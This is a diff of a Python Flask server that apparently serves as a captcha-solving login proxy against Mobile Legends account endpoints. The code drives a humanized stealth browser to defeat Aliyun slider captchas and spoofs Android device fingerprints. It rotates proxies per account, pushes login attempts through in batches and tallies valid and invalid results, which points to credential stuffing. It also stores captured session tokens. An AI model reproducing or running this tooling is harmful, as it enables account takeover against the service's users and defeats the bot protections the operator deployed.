@@ -1,61 +1,14 @@
 # -*- coding: utf-8 -*-
 # author: Tyraaah
 """
-hostserver.py — WAF Solver (browser-backed warm-page pool) + login proxy
-
-Default port: 5556. Override via `--port N` or WAF_PORT env.
-
-Fixes R1_BLOCKED and the FETCH_ERR:timeout storm by:
-  - per-attempt AbortController (no shared abort across re-fires)
-  - post-solve polling of the SAME promise (Aliyun SDK auto-resubmits)
-  - only re-fire when the promise is genuinely dead
-  - acw_tc + acw_sc__v2 both captured after the fetch fully resolves
-
-Kept:
-  - cycle reset every WAF_CYCLE_EVERY solves
-  - timeout watchdog + dead-batch watchdog
-  - pending_logins queue, kill_gen, monitor page, Cloudflare tunnel
-
-Multi-browser (v3.9):
-  - WAF_BROWSERS (default 5, clamped 1..16) browser instances, launched
-    in parallel at pool init — launch-then-use, not launch-as-needed
-  - WAF_WARM_PAGES warm pages (default = WAF_BROWSERS), distributed
-    round-robin across slots
-  - dead slots detected via browser.is_connected() and relaunched
-
-Warm cycle (v4.0):
-  - every WARM_CYCLE_EVERY (default 50) client operations, drain the
-    warm queue + close every context, sleep a random jitter, then
-    rebuild all warm pages from scratch. Replaces the 502 storm you get
-    when the pool goes stale after ~50 solves.
-  - /api/rewarm endpoint blocks until queue depth >= WARM_SIZE, or
-    triggers a warm cycle if none is running. patch.py hits this
-    between batches.
-
-Two-instance (v4.1):
-  - --port arg + tokens_{PORT}.txt per instance so 5555 and 5556 don't
-    stomp each other. Bind failures exit with a clear message.
-
-502 restart (v4.2):
-  - Every /api/waf + /api/login that returns HTTP 502 increments a
-    counter. Any non-502 response resets it. When the counter hits
-    RESTART_ON_502 (default 8, env 5..10, 0=disable), the process:
-      1. Writes to restart_history_{PORT}.json (crash-loop guard)
-      2. Sleeps 2-6s jitter (let the current request finish)
-      3. Best-effort closes all browsers (10s timeout)
-      4. os.execv on POSIX / detached Popen+exit on Windows
-    Client sees connection-refused for ~3-5s during re-bind, then
-    the fresh process is live with a clean warm pool.
-  - Crash-loop guard: max 5 restarts per 600s. After that, 502s keep
-    flowing but no restart fires — manual intervention required.
+hostserver.py — WAF Solver + login proxy + auto email-bind
 """
 import hashlib, json, sys, time, random, string, threading, uuid, os, re, tempfile, shutil, subprocess, gzip, queue, math, asyncio
 from collections import deque as _deque
 from flask import Flask, Response, request, jsonify
 from urllib.parse import quote as _url_quote
 from datetime import datetime
-# Windows consoles default to cp437/cp1252. Force UTF-8 and never raise on an
-# unencodable character inside a Flask view (that turns into a 500).
+
 for _stream in (sys.stdout, sys.stderr):
     try:
         _stream.reconfigure(encoding='utf-8', errors='backslashreplace')
@@ -72,7 +25,7 @@ try:
     _HAS_BROWSER = True
 except ImportError:
     _HAS_BROWSER = False
-    print("[!] cloakbrowser not installed — /api/waf and /api/login will return 502 until you `pip install cloakbrowser`", flush=True)
+    print("[!] cloakbrowser not installed — browser routes will 502", flush=True)
 
 app = Flask(__name__)
 
@@ -80,20 +33,11 @@ LOGIN_URL  = 'https://accountmtapi.mobilelegends.com'
 LOGIN_PAGE = 'https://mtacc.mobilelegends.com/v3.0/inapp/loginbyemail'
 MONITOR_KEY = 'ABCD1234'
 HERE = os.path.dirname(os.path.abspath(__file__))
-PORT = int(os.getenv("WAF_PORT", "5556"))
+PORT = int(os.getenv("WAF_PORT", "5555"))
 
-# * cycle config *
 CYCLE_EVERY = int(os.getenv("WAF_CYCLE_EVERY", "100"))
 _cycle_count = 0
 _cycle_lock = threading.Lock()
-
-# * staging slider distance override (test-mode only) *
-# When WAF_STAGING_SLIDER_DIST is set to a positive integer (e.g. 290) in a
-# staging/authorised environment, it replaces the 280 px hard-coded fallback
-# that is used ONLY when the live DOM measurement (box["mt"]) is unavailable.
-# The live DOM measurement always takes precedence; this value is never used
-# during a normal run where the page returns a valid mt value.  Set to 0
-# (default) to keep the original 280 px fallback and normal behaviour.
 STAGING_SLIDER_DIST = int(os.getenv("WAF_STAGING_SLIDER_DIST", "0"))
 
 def _bump_cycle():
@@ -109,15 +53,11 @@ def _reset_cycle():
         _cycle_count = 0
         return old
 
-# * token save — per-port file so two instances on one host don't stomp *
-TOKEN_FILE = os.path.join(
-    os.path.dirname(os.path.abspath(__file__)), f'tokens_{PORT}.txt')
+TOKEN_FILE = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'tokens.txt')
 _token_file_lock = threading.Lock()
-
 _token_save_queue = queue.Queue()
 
 def _token_save_worker():
-    """Background thread: drain token save queue to avoid blocking Flask handlers."""
     while True:
         try:
             token_data = _token_save_queue.get()
@@ -144,138 +84,34 @@ def _token_save_worker():
 threading.Thread(target=_token_save_worker, daemon=True, name="token-save").start()
 
 def _save_token_url(token_data):
-    """Enqueue token save – never blocks the Flask request thread."""
     try:
         if token_data.get('u_asig'):
             _token_save_queue.put_nowait(token_data)
     except queue.Full:
-        pass  # drop under extreme backpressure
+        pass
 
-# * proxies — rotating pool, health-scored, sticky-per-account *
 PROXIES = []
-_proxy_stats  = {}
-_proxy_lock   = threading.Lock()
-_sticky_map   = {}
-_sticky_lock  = threading.Lock()
-PROXY_COOLDOWN_S   = float(os.getenv("WAF_PROXY_COOLDOWN", "60"))
-PROXY_MIN_OK_RATIO = float(os.getenv("WAF_PROXY_MIN_OK", "0.25"))
-PROXY_MIN_SAMPLES  = int(os.getenv("WAF_PROXY_MIN_SAMPLES", "5"))
 
 def _load_proxies(path):
     global PROXIES
     try:
-        with open(path, 'r', encoding='utf-8') as f:
-            raw = [ln.strip() for ln in f
-                   if ln.strip() and not ln.lstrip().startswith('#')]
+        with open(path, 'r') as f:
+            raw = [line.strip() for line in f if line.strip()]
+        seen = set()
+        for p in raw:
+            if p not in seen:
+                seen.add(p)
+                PROXIES.append(f"http://{p}")
+        print(f"  \033[93m* Loaded {len(PROXIES)} unique proxies from {path}\033[0m", flush=True)
     except FileNotFoundError:
         print(f"  \033[91m* Proxy file not found: {path}\033[0m", flush=True)
-        return 0
-    seen, new_list = set(), []
-    for p in raw:
-        norm = p if p.startswith(('http://', 'https://', 'socks5://')) else f"http://{p}"
-        if norm not in seen:
-            seen.add(norm)
-            new_list.append(norm)
-    with _proxy_lock:
-        PROXIES[:] = new_list
-        now = time.time()
-        for url in new_list:
-            _proxy_stats.setdefault(
-                url, {'ok': 0, 'fail': 0, 'last': 0.0, 'cooldown_until': 0.0})
-        for stale in [u for u in _proxy_stats if u not in seen]:
-            _proxy_stats.pop(stale, None)
-    with _sticky_lock:
-        for acct in [a for a, u in _sticky_map.items() if u not in seen]:
-            _sticky_map.pop(acct, None)
-    print(f"  \033[93m* Loaded {len(new_list)} unique proxies from {path}\033[0m", flush=True)
-    return len(new_list)
 
-
-def _reload_proxies_worker():
-    path = os.path.join(HERE, 'proxies.txt')
-    last_mtime = 0.0
-    while True:
-        try:
-            try:
-                mt = os.path.getmtime(path)
-            except FileNotFoundError:
-                mt = 0.0
-            if mt > last_mtime:
-                last_mtime = mt
-                if _load_proxies(path) > 0:
-                    _log(f"proxies.txt reloaded ({len(PROXIES)} entries)")
-        except Exception:
-            pass
-        time.sleep(10)
-
-
-def _pick_proxy(account=None):
-    now = time.time()
-    with _proxy_lock:
-        if not PROXIES:
-            return None
-        healthy = [p for p in PROXIES
-                   if _proxy_stats[p]['cooldown_until'] <= now]
-        if not healthy:
-            healthy = sorted(
-                PROXIES, key=lambda p: _proxy_stats[p]['cooldown_until'])[:1]
-
-        def _score(p):
-            s = _proxy_stats[p]
-            n = s['ok'] + s['fail'] + 1
-            return s['ok'] / n + random.random() * 0.01
-
-        chosen = max(healthy, key=_score)
-        _proxy_stats[chosen]['last'] = now
-
-    if account:
-        with _sticky_lock:
-            bound = _sticky_map.get(account)
-            if bound in healthy:
-                chosen = bound
-            else:
-                _sticky_map[account] = chosen
-    return chosen
-
-
-def _record_proxy_outcome(proxy_url, ok):
-    if not proxy_url:
-        return
-    with _proxy_lock:
-        s = _proxy_stats.get(proxy_url)
-        if not s:
-            return
-        if ok:
-            s['ok'] += 1
-        else:
-            s['fail'] += 1
-            total = s['ok'] + s['fail']
-            if total >= PROXY_MIN_SAMPLES and (s['ok'] / total) < PROXY_MIN_OK_RATIO:
-                s['cooldown_until'] = time.time() + PROXY_COOLDOWN_S
-                short = proxy_url.split('@')[-1]
-                print(f"  \033[93m* proxy cooled {short} "
-                      f"ok={s['ok']} fail={s['fail']} "
-                      f"cooldown={PROXY_COOLDOWN_S:.0f}s\033[0m", flush=True)
-
-
-def _get_proxy(account=None):
-    p = _pick_proxy(account)
-    if not p:
+def _get_proxy():
+    if not PROXIES:
         return None
+    p = random.choice(PROXIES)
     return {'http': p, 'https': p}
 
-
-def _proxy_summary():
-    now = time.time()
-    with _proxy_lock:
-        total = len(PROXIES)
-        cooling = sum(1 for p in PROXIES
-                      if _proxy_stats[p]['cooldown_until'] > now)
-        healthy = total - cooling
-    return {'total': total, 'healthy': healthy, 'cooling': cooling}
-
-
-# * devices *
 DEVICES = [
     {'model':'SM-A055F','build':'AP3A.240905.015.A2','ver':'15','imp':'chrome','cv':'131.0.6778.200','brand':'"Chromium";v="131","Not_A Brand";v="24"'},
     {'model':'SM-A155F','build':'UP1A.231005.007',   'ver':'14','imp':'chrome','cv':'128.0.6613.146','brand':'"Chromium";v="128","Not;A=Brand";v="24"'},
@@ -310,7 +146,6 @@ def _make_sec_headers(dev):
         'Sec-Ch-Ua-Platform-Version': f'"{dev["ver"]}.0.0"',
     }
 
-# * session store *
 waf_sessions = {}
 waf_sessions_lock = threading.Lock()
 
@@ -323,7 +158,6 @@ def _store_session(sid, dev, proxy, ua, sess):
             for k in expired:
                 del waf_sessions[k]
 
-# * state *
 TOKEN_EXPIRY = 120
 lock        = threading.Lock()
 token_pool  = _deque()
@@ -339,10 +173,7 @@ logs        = _deque(maxlen=200)
 consumer_stats = {}
 consumer_lock  = threading.Lock()
 
-# --- consecutive-timeout watchdog -----------------------------------------
 TIMEOUT_WATCHDOG = int(os.getenv("WAF_TIMEOUT_WATCHDOG", "6"))
-
-# --- dead-batch watchdog ---------------------------------------------------
 DEAD_BATCH_THRESHOLD = int(os.getenv("WAF_DEAD_BATCH", "40"))
 DEAD_BATCH_WINDOW = float(os.getenv("WAF_DEAD_BATCH_WINDOW", "180"))
 WATCHDOG_COOLDOWN = float(os.getenv("WAF_WATCHDOG_COOLDOWN", "30"))
@@ -367,9 +198,7 @@ def _current_kill_gen():
     with _kill_gen_lock:
         return _kill_gen
 
-
 def _watchdog_reset():
-    """Server-side recovery equivalent to pressing Kill & Reset."""
     _bump_kill_gen()
     _reset_cycle()
     with pending_logins_lock:
@@ -396,7 +225,6 @@ def _watchdog_reset():
     except Exception:
         pass
 
-
 def _record_timeout():
     global _consecutive_timeouts, _last_watchdog_reset
     with _timeout_lock:
@@ -409,19 +237,16 @@ def _record_timeout():
             return False
         _last_watchdog_reset = now
         _consecutive_timeouts = 0
-    print(f"  \033[93m* WATCHDOG: {streak} consecutive timeouts * reset, continuing\033[0m", flush=True)
+    print(f"  \033[93m* WATCHDOG: {streak} consecutive timeouts * reset\033[0m", flush=True)
     _watchdog_reset()
     return True
-
 
 def _record_alive():
     global _consecutive_timeouts
     with _timeout_lock:
         _consecutive_timeouts = 0
 
-
 def record_login_verdict(kind):
-    """kind: "valid" | "invalid" | "error". Detects a poisoned batch."""
     global _dead_streak, _dead_ok_since_reset, _dead_first_ts
     now = time.time()
     with _dead_lock:
@@ -449,153 +274,10 @@ def record_login_verdict(kind):
             return False
         _dead_streak = 0
         _dead_first_ts = 0.0
-    print(f"  \033[91m* DEAD BATCH: {streak} INVALID in {span:.0f}s with 0 VALID "
-          f"* resetting (was kill & reset by hand)\033[0m", flush=True)
-    try:
-        _log(f"dead batch detected: {streak} invalid / {span:.0f}s", False)
-    except Exception:
-        pass
+    print(f"  \033[91m* DEAD BATCH: {streak} INVALID in {span:.0f}s * reset\033[0m", flush=True)
     _watchdog_reset()
     return True
 
-
-# --- 502 restart watchdog ------------------------------------------------
-# Consecutive /api/waf + /api/login 502s trigger a full process re-exec.
-# Any non-502 response from those endpoints resets the counter. Crash-loop
-# guard persists to disk so restart storms don't loop forever.
-RESTART_ON_502 = int(os.getenv("WAF_RESTART_ON_502", "8"))
-RESTART_502_JITTER_MIN = float(os.getenv("WAF_RESTART_JITTER_MIN", "2.0"))
-RESTART_502_JITTER_MAX = float(os.getenv("WAF_RESTART_JITTER_MAX", "6.0"))
-RESTART_HISTORY_LIMIT = int(os.getenv("WAF_RESTART_HISTORY_LIMIT", "5"))
-RESTART_HISTORY_WINDOW = float(os.getenv("WAF_RESTART_HISTORY_WINDOW", "600"))
-RESTART_HISTORY_FILE = os.path.join(HERE, f'restart_history_{PORT}.json')
-
-_consecutive_502 = 0
-_consec_502_lock = threading.Lock()
-_restart_in_progress = threading.Event()
-_last_blocked_warn = 0.0
-
-def _read_restart_history():
-    try:
-        with open(RESTART_HISTORY_FILE, 'r', encoding='utf-8') as f:
-            d = json.load(f)
-        if isinstance(d, list):
-            now = time.time()
-            return [float(x) for x in d
-                    if isinstance(x, (int, float))
-                    and now - float(x) < RESTART_HISTORY_WINDOW]
-    except Exception:
-        pass
-    return []
-
-def _write_restart_history(hist):
-    try:
-        with open(RESTART_HISTORY_FILE, 'w', encoding='utf-8') as f:
-            json.dump(hist, f)
-    except Exception:
-        pass
-
-def _can_restart():
-    hist = _read_restart_history()
-    if len(hist) >= RESTART_HISTORY_LIMIT:
-        return False, f"{len(hist)} restarts in last {int(RESTART_HISTORY_WINDOW)}s"
-    return True, ""
-
-def _record_ok_502():
-    global _consecutive_502
-    with _consec_502_lock:
-        _consecutive_502 = 0
-
-def _record_502():
-    global _consecutive_502, _last_blocked_warn
-    trigger = False
-    n = 0
-    with _consec_502_lock:
-        _consecutive_502 += 1
-        n = _consecutive_502
-        if RESTART_ON_502 <= 0 or n < RESTART_ON_502:
-            return
-        if _restart_in_progress.is_set():
-            return
-        can, why = _can_restart()
-        if can:
-            hist = _read_restart_history()
-            hist.append(time.time())
-            _write_restart_history(hist)
-            _restart_in_progress.set()
-            trigger = True
-        else:
-            now = time.time()
-            if now - _last_blocked_warn > 60:
-                _last_blocked_warn = now
-                print(f"  \033[91m* RESTART BLOCKED ({why}) — {n} consecutive "
-                      f"502s, manual intervention needed\033[0m", flush=True)
-    if trigger:
-        _spawn_restart_thread(f"{n} consecutive 502s")
-
-def _spawn_restart_thread(reason):
-    jitter = random.uniform(RESTART_502_JITTER_MIN, RESTART_502_JITTER_MAX)
-    print(f"  \033[91m* RESTART TRIGGERED ({reason}) — full re-exec in "
-          f"{jitter:.1f}s\033[0m", flush=True)
-    try:
-        _log(f"502 restart: {reason}", False)
-    except Exception:
-        pass
-
-    def _do_restart():
-        time.sleep(jitter)
-        try:
-            sys.stdout.flush()
-            sys.stderr.flush()
-        except Exception:
-            pass
-        # Close browsers first so they don't orphan on execv
-        try:
-            if _waf_loop is not None and _waf_browsers:
-                async def _close_all():
-                    for b in list(_waf_browsers.values()):
-                        try:
-                            await b.close()
-                        except Exception:
-                            pass
-                try:
-                    fut = asyncio.run_coroutine_threadsafe(_close_all(), _waf_loop)
-                    fut.result(timeout=10)
-                except Exception:
-                    pass
-        except Exception:
-            pass
-        # Absolute argv[0] so restart works regardless of cwd
-        try:
-            argv = [os.path.abspath(sys.argv[0])] + list(sys.argv[1:])
-        except Exception:
-            argv = list(sys.argv)
-        if os.name == 'nt':
-            try:
-                flags = getattr(subprocess, 'DETACHED_PROCESS', 0)
-                subprocess.Popen(
-                    [sys.executable] + argv,
-                    cwd=os.getcwd(),
-                    creationflags=flags,
-                    close_fds=True,
-                )
-            except Exception as e:
-                print(f"  \033[91m* restart spawn failed: {e}\033[0m", flush=True)
-            os._exit(0)
-        else:
-            try:
-                os.execv(sys.executable, [sys.executable] + argv)
-            except Exception as e:
-                print(f"  \033[91m* execv failed: {e}\033[0m", flush=True)
-                os._exit(1)
-
-    t = threading.Thread(target=_do_restart, daemon=False, name="full-restart")
-    t.start()
-
-# --- end 502 restart watchdog --------------------------------------------
-
-
-# * pending login queue *
 pending_logins = {}
 pending_logins_lock = threading.RLock()
 
@@ -660,13 +342,8 @@ threading.Thread(target=_cleanup_expired_tokens, daemon=True).start()
 def _log(msg, ok=True):
     logs.append({'ts': datetime.now().strftime('%H:%M:%S'), 'msg': msg, 'ok': ok})
 
-# ══════════════════════════════════════════════════════════════════════════
-#  BROWSER + WARM-PAGE POOL
-# ══════════════════════════════════════════════════════════════════════════
 WAF_FETCH_URL       = 'https://accountmtapi.mobilelegends.com/'
-BROWSER_COUNT       = max(1, min(16, int(os.environ.get('WAF_BROWSERS', '5'))))
-WARM_SIZE           = int(os.environ.get('WAF_WARM_PAGES', str(BROWSER_COUNT)))
-WARM_SIZE           = max(WARM_SIZE, BROWSER_COUNT)
+WARM_SIZE           = int(os.environ.get('WAF_WARM_PAGES', '4'))
 WARM_REBUILD_USE    = int(os.environ.get('WAF_WARM_REBUILD', '20'))
 POLL_INTERVAL_S     = float(os.environ.get('WAF_POLL_INTERVAL', '0.08'))
 WAF_FETCH_TIMEOUT_S = int(os.environ.get('WAF_SOLVE_TIMEOUT', '45'))
@@ -675,26 +352,18 @@ _DEBUG = os.environ.get('WAF_DEBUG', '1') != '0'
 def dbg(m):
     if _DEBUG: print(f"  DBG {m}", flush=True)
 
-# --- warm cycle (every N client ops, drain + rebuild with jitter) ----------
-WARM_CYCLE_EVERY    = int(os.environ.get('WAF_WARM_CYCLE', '50'))
-WARM_CYCLE_JITTER_MIN = float(os.environ.get('WAF_WARM_JITTER_MIN', '2.0'))
-WARM_CYCLE_JITTER_MAX = float(os.environ.get('WAF_WARM_JITTER_MAX', '8.0'))
-_warm_cycle_count   = 0
-_warm_cycle_lock    = threading.Lock()
-_warm_cycle_running = False
+_waf_browser      = None
+_waf_browser_lock = threading.Lock()
+_waf_loop         = None
+_waf_loop_ready   = threading.Event()
 
-_waf_browsers      = {}
-_waf_browser_locks = {}
-_waf_browsers_lock = threading.Lock()
-_waf_loop          = None
-_waf_loop_ready    = threading.Event()
-
-_warm_queue = None
-_warm_init  = None
+_warm_queue   = None
+_warm_init    = None
+_warm_browser = None
 
 def _ensure_waf_loop():
     global _waf_loop
-    with _waf_browsers_lock:
+    with _waf_browser_lock:
         if _waf_loop is not None:
             return _waf_loop
         _waf_loop = asyncio.new_event_loop()
@@ -706,47 +375,13 @@ def _ensure_waf_loop():
         _waf_loop_ready.wait(timeout=5)
         return _waf_loop
 
-def _slot_lock(idx):
-    lk = _waf_browser_locks.get(idx)
-    if lk is None:
-        lk = asyncio.Lock()
-        _waf_browser_locks[idx] = lk
-    return lk
+async def _get_waf_browser():
+    global _waf_browser
+    if _waf_browser is None:
+        _waf_browser = await launch_async(headless=False, humanize=True)
+    return _waf_browser
 
-def _browser_alive(b):
-    if b is None:
-        return False
-    try:
-        fn = getattr(b, 'is_connected', None)
-        if callable(fn):
-            return bool(fn())
-    except Exception:
-        return False
-    return True
-
-async def _get_browser(idx=0, force_new=False):
-    idx %= BROWSER_COUNT
-    lk = _slot_lock(idx)
-    async with lk:
-        b = _waf_browsers.get(idx)
-        if force_new and b is not None:
-            try: await b.close()
-            except Exception: pass
-            _waf_browsers.pop(idx, None)
-            b = None
-        if not _browser_alive(b):
-            if b is not None:
-                try: await b.close()
-                except Exception: pass
-            dbg(f"launching browser slot {idx}/{BROWSER_COUNT}")
-            b = await launch_async(headless=False, humanize=True)
-            _waf_browsers[idx] = b
-            print(f"  \033[92m* browser slot {idx} online "
-                  f"({sum(1 for x in _waf_browsers.values() if _browser_alive(x))}/{BROWSER_COUNT})\033[0m", flush=True)
-        return b
-
-async def _make_warm_page(bidx=0, wid=0):
-    browser = await _get_browser(bidx)
+async def _make_warm_page(browser, wid=0):
     ctx = await browser.new_context(has_touch=True)
     page = await ctx.new_page()
     page.set_default_timeout(25000)
@@ -756,9 +391,7 @@ async def _make_warm_page(bidx=0, wid=0):
         dbg(f"w{wid} goto failed: {str(e)[:120]}")
     try:
         await page.wait_for_selector("#aliyunCaptcha-sliding-slider", timeout=4000)
-        dbg(f"w{wid} WAF slider appeared on load")
         ok, reason = await _solve_waf_in_page(page, ctx, wid)
-        dbg(f"w{wid} pre-solve on make: {reason}")
         if ok:
             await asyncio.sleep(0.5)
     except Exception:
@@ -772,60 +405,46 @@ async def _make_warm_page(bidx=0, wid=0):
         except Exception:
             break
         await asyncio.sleep(0.3)
-    dbg(f"w{wid} page ready (b{bidx})")
-    return (ctx, page, wid, 0, bidx)
+    return (ctx, page, wid, 0)
 
 async def _init_warm_pool():
-    global _warm_queue, _warm_init
+    global _warm_queue, _warm_browser, _warm_init
     if _warm_queue is not None:
         return
+    _warm_browser = await _get_waf_browser()
     _warm_queue = asyncio.Queue()
     _warm_init = asyncio.Event()
-
     async def _prime():
-        res = await asyncio.gather(
-            *[_get_browser(i) for i in range(BROWSER_COUNT)],
-            return_exceptions=True,
-        )
-        ok = sum(1 for r in res if not isinstance(r, Exception))
-        for i, r in enumerate(res):
-            if isinstance(r, Exception):
-                print(f"  \033[91m* browser slot {i} launch failed: {r}\033[0m", flush=True)
-        print(f"  \033[92m* {ok}/{BROWSER_COUNT} browsers online, "
-              f"priming {WARM_SIZE} warm pages\033[0m", flush=True)
         for wid in range(WARM_SIZE):
-            bidx = wid % BROWSER_COUNT
             try:
-                item = await _make_warm_page(bidx, wid)
+                item = await _make_warm_page(_warm_browser, wid)
                 _warm_queue.put_nowait(item)
             except Exception as e:
-                print(f"  \033[91m* warm prime err w{wid} (b{bidx}): {e}\033[0m", flush=True)
+                print(f"  \033[91m* warm prime err w{wid}: {e}\033[0m", flush=True)
         _warm_init.set()
-        print(f"  \033[92m* Warm pool ready "
-              f"({_warm_queue.qsize()}/{WARM_SIZE} pages across "
-              f"{sum(1 for x in _waf_browsers.values() if _browser_alive(x))}/{BROWSER_COUNT} browsers)\033[0m", flush=True)
-
+        print(f"  \033[92m* Warm pool ready ({WARM_SIZE} pages)\033[0m", flush=True)
     asyncio.ensure_future(_prime())
 
 async def _acquire_warm():
     if _warm_queue is None:
         await _init_warm_pool()
     try:
-        await asyncio.wait_for(_warm_init.wait(), timeout=60)
+        await asyncio.wait_for(_warm_init.wait(), timeout=30)
     except asyncio.TimeoutError:
         pass
     try:
         return await asyncio.wait_for(_warm_queue.get(), timeout=30)
     except asyncio.TimeoutError:
-        bidx = random.randrange(BROWSER_COUNT)
-        return await _make_warm_page(bidx, 0)
+        browser = _warm_browser or await _get_waf_browser()
+        return await _make_warm_page(browser, 0)
 
-async def _rearm(ctx, page, wid, uses, bidx):
+async def _rearm(ctx, page, wid, uses):
     try:
         if uses + 1 >= WARM_REBUILD_USE:
             try: await ctx.close()
             except Exception: pass
-            _warm_queue.put_nowait(await _make_warm_page(bidx, wid))
+            browser = _warm_browser or await _get_waf_browser()
+            _warm_queue.put_nowait(await _make_warm_page(browser, wid))
             return
         await page.goto("about:blank", wait_until="commit", timeout=8000)
         await page.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=20000)
@@ -834,7 +453,6 @@ async def _rearm(ctx, page, wid, uses, bidx):
                 "()=>!!document.getElementById('aliyunCaptcha-sliding-slider')")
             if has_slider:
                 ok, reason = await _solve_waf_in_page(page, ctx, wid)
-                dbg(f"w{wid} rearm pre-solve: {reason}")
                 if ok:
                     await asyncio.sleep(0.5)
         except Exception:
@@ -848,118 +466,19 @@ async def _rearm(ctx, page, wid, uses, bidx):
             except Exception:
                 break
             await asyncio.sleep(0.3)
-        _warm_queue.put_nowait((ctx, page, wid, uses + 1, bidx))
+        _warm_queue.put_nowait((ctx, page, wid, uses + 1))
     except Exception:
         try: await ctx.close()
         except Exception: pass
         try:
-            _warm_queue.put_nowait(await _make_warm_page(bidx, wid))
+            browser = _warm_browser or await _get_waf_browser()
+            _warm_queue.put_nowait(await _make_warm_page(browser, wid))
         except Exception:
             pass
 
-def _spawn_rearm(ctx, page, wid, uses, bidx):
-    asyncio.ensure_future(_rearm(ctx, page, wid, uses, bidx))
+def _spawn_rearm(ctx, page, wid, uses):
+    asyncio.ensure_future(_rearm(ctx, page, wid, uses))
 
-
-# ── WARM CYCLE ──────────────────────────────────────────────────────────────
-def _bump_warm_cycle():
-    global _warm_cycle_count
-    if WARM_CYCLE_EVERY <= 0:
-        return False, 0
-    with _warm_cycle_lock:
-        _warm_cycle_count += 1
-        n = _warm_cycle_count
-        fired = (n % WARM_CYCLE_EVERY == 0) and not _warm_cycle_running
-        return fired, n
-
-
-async def _warm_cycle_body(reason):
-    jitter = random.uniform(WARM_CYCLE_JITTER_MIN, WARM_CYCLE_JITTER_MAX)
-    print(f"  \033[93m* WARM CYCLE start ({reason}) "
-          f"jitter={jitter:.1f}s\033[0m", flush=True)
-    await asyncio.sleep(jitter)
-
-    drained = 0
-    if _warm_queue is not None:
-        while not _warm_queue.empty():
-            try:
-                item = _warm_queue.get_nowait()
-            except asyncio.QueueEmpty:
-                break
-            except Exception:
-                break
-            try:
-                ctx = item[0]
-                if ctx is not None:
-                    try:
-                        await ctx.close()
-                    except Exception:
-                        pass
-                drained += 1
-            except Exception:
-                pass
-
-    print(f"  \033[93m* WARM CYCLE drained {drained}, rebuilding "
-          f"{WARM_SIZE}\033[0m", flush=True)
-
-    rebuilt = 0
-    for wid in range(WARM_SIZE):
-        bidx = wid % BROWSER_COUNT
-        try:
-            item = await _make_warm_page(bidx, wid)
-            _warm_queue.put_nowait(item)
-            rebuilt += 1
-        except Exception as e:
-            print(f"  \033[91m* WARM CYCLE rebuild err w{wid} (b{bidx}): "
-                  f"{e}\033[0m", flush=True)
-
-    sz = _warm_queue.qsize() if _warm_queue else 0
-    print(f"  \033[92m* WARM CYCLE done (rebuilt={rebuilt} "
-          f"queue={sz}/{WARM_SIZE})\033[0m", flush=True)
-
-
-async def _async_warm_cycle(reason):
-    global _warm_cycle_running
-    with _warm_cycle_lock:
-        if _warm_cycle_running:
-            return
-        _warm_cycle_running = True
-    try:
-        await _warm_cycle_body(reason)
-    except Exception as e:
-        print(f"  \033[91m* WARM CYCLE err: {e}\033[0m", flush=True)
-    finally:
-        with _warm_cycle_lock:
-            _warm_cycle_running = False
-
-
-def _trigger_warm_cycle_async(reason):
-    try:
-        loop = _ensure_waf_loop()
-        asyncio.run_coroutine_threadsafe(_async_warm_cycle(reason), loop)
-    except Exception as e:
-        print(f"  \033[91m* WARM CYCLE spawn err: {e}\033[0m", flush=True)
-
-
-def _warm_snapshot():
-    try:
-        sz = _warm_queue.qsize() if _warm_queue is not None else 0
-    except Exception:
-        sz = 0
-    with _warm_cycle_lock:
-        running = _warm_cycle_running
-        count = _warm_cycle_count
-    return {
-        'warm_current': sz,
-        'warm_cycle_every': WARM_CYCLE_EVERY,
-        'warm_cycle_count': count,
-        'warm_cycle_running': running,
-    }
-# ────────────────────────────────────────────────────────────────────────────
-
-# ══════════════════════════════════════════════════════════════════════════
-#  IN-PAGE FETCH + SLIDER SOLVER
-# ══════════════════════════════════════════════════════════════════════════
 FETCH_HEADERS = {
     "Content-Type": "application/json",
     "Accept": "application/json, text/plain, */*",
@@ -986,13 +505,11 @@ def _abortable_fetch_js(body, var_name="__loginPromise",
         f"}})();"
     )
 
-
 def _abort_js(var_name, abort_var):
     return (f"()=>{{try{{if(window.{abort_var})window.{abort_var}.abort()}}"
             f"catch(e){{}};"
             f"try{{delete window.{var_name}}}catch(e){{}};"
             f"try{{delete window.{abort_var}}}catch(e){{}}}}")
-
 
 async def _collect_cookies(ctx):
     cookies = {}
@@ -1095,7 +612,6 @@ async def _solve_waf_in_page(page, ctx, wid=0):
             return
         try:
             text = await response.text()
-            dbg(f"verify resp: {response.status} {url[-70:]} body={text[:100]}")
             if ('"VerifyResult":true' in text
                 or '"success":true' in text
                 or '"Success":true' in text):
@@ -1106,7 +622,6 @@ async def _solve_waf_in_page(page, ctx, wid=0):
 
     sx = box["x"] + box["w"] / 2
     sy = box["y"] + box["h"] / 2
-    dbg(f"w{wid} sliding {int(dist)}px")
     dragged = await _human_drag(ctx, page, sx, sy, dist)
 
     solved, reason = False, ("drag_failed" if not dragged else "slider_still_visible")
@@ -1142,7 +657,6 @@ async def _solve_waf_in_page(page, ctx, wid=0):
     except Exception: pass
     return solved, reason
 
-
 async def _poll_login_attempt(page, ctx, wid, promise_var, abort_var,
                               attempt_idx, max_wait_s):
     started = time.time()
@@ -1164,10 +678,8 @@ async def _poll_login_attempt(page, ctx, wid, promise_var, abort_var,
             return combined["res"], solved, "fetch_done"
 
         if combined.get("slider"):
-            dbg(f"w{wid} attempt{attempt_idx} solving slider...")
             ok, _r = await _solve_waf_in_page(page, ctx, wid)
             if ok:
-                dbg(f"w{wid} attempt{attempt_idx} verify confirmed")
                 solved = True
                 re_submit_deadline = time.time() + 8
                 while time.time() < re_submit_deadline:
@@ -1183,23 +695,17 @@ async def _poll_login_attempt(page, ctx, wid, promise_var, abort_var,
                     if combined2.get("res") and combined2["res"] != "__PENDING__":
                         return combined2["res"], solved, "post_solve"
                     if combined2.get("slider"):
-                        dbg(f"w{wid} attempt{attempt_idx} new slider post-solve")
                         break
                     await asyncio.sleep(0.1)
                 if time.time() >= re_submit_deadline:
                     return None, solved, "post_solve_no_resubmit"
             else:
-                dbg(f"w{wid} attempt{attempt_idx} slider solve failed")
                 await asyncio.sleep(0.3)
 
         await asyncio.sleep(POLL_INTERVAL_S)
 
     return None, solved, "poll_timeout"
 
-
-# ══════════════════════════════════════════════════════════════════════════
-#  BROWSER-BACKED WAF FETCH  (/api/waf probe path)
-# ══════════════════════════════════════════════════════════════════════════
 async def _async_fetch_waf_browser():
     if not _HAS_BROWSER:
         return None, {}, "browser_not_available", None
